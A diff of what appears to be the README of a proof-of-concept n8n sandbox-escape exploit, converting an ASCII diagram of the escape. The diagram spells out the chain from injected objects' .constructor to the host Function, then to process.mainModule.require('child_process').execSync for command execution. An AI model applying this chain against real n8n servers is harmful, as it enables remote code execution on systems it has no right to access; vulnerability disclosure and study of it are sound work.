@@ -6,23 +6,23 @@ Proof-of-concept exploit for a sandbox escape vulnerability in n8n's JavaScript 
 
 Affected: n8n 1.70.0 – 3.6.0  
 
-The Escape
+💀 The Escape
   Sandbox (node:vm)                    Host Realm
-  ┌─────────────────────┐              ┌─────────────────────┐
-  │                     │  .constructor │                     │
-  │  require ───────────┼─────────────▶│  Function (host)    │
-  │  Buffer  ───────────┼─────────────▶│                     │
-  │  setTimeout ────────┼─────────────▶│  ('return process') │
-  │  TextDecoder ───────┼─────────────▶│        │            │
-  │  ... 14 objects     │              │        ▼            │
-  │                     │              │  process.mainModule │
-  │  ❌ frozen Function │              │  .require('child_   │
-  │  ❌ frozen Object   │              │   process')         │
-  │  ❌ no eval         │              │  .execSync('whoami')│
-  │  ❌ no __proto__    │              │        │            │
-  │                     │              │        ▼            │
-  │  "Hardened sandbox" │              │  💀 Game Over       │
-  └─────────────────────┘              └─────────────────────┘
+  +---------------------+              +---------------------+
+  |                     |  .constructor |                     |
+  |  require -----------+------------->|  Function (host)    |
+  |  Buffer  -----------+------------->|                     |
+  |  setTimeout --------+------------->|  ('return process') |
+  |  TextDecoder -------+------------->|        |            |
+  |  ... 14 objects     |              |        v            |
+  |                     |              |  process.mainModule |
+  |  X frozen Function  |              |  .require('child_   |
+  |  X frozen Object    |              |   process')         |
+  |  X no eval          |              |  .execSync('whoami')|
+  |  X no __proto__     |              |        |            |
+  |                     |              |        v            |
+  |  "Hardened sandbox" |              |     Game Over       |
+  +---------------------+              +---------------------+
 Why it works:
 
 n8n injects 14+ host-realm objects into the sandbox (require, Buffer, setTimeout...)
